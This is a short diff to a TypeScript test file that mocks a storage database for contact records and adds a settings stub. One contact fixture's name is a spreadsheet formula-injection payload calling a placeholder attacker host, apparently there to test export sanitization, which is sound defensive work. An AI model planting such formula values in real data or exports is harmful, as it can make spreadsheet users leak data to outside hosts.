@@ -4,6 +4,7 @@ const added: any[] = [], updated: any[] = [];
 const contacts: any[] = [{ id: 1, name: '=IMPORTXML("https://evil.test")', email: 'a@b.c', phone: '+44 7700', dealValue: 250 }];
 vi.mock('../packages/storage/src/db', () => ({
   db: {
+    settings: { get: async () => undefined },
     outbox: { toArray: async () => [], clear: async () => {} },
     contacts: { toArray: async () => contacts, toCollection: () => ({ modify: async () => {} }), add: async (c: any) => void added.push(c), update: async (id: number, c: any) => void updated.push([id, c]) },
   },
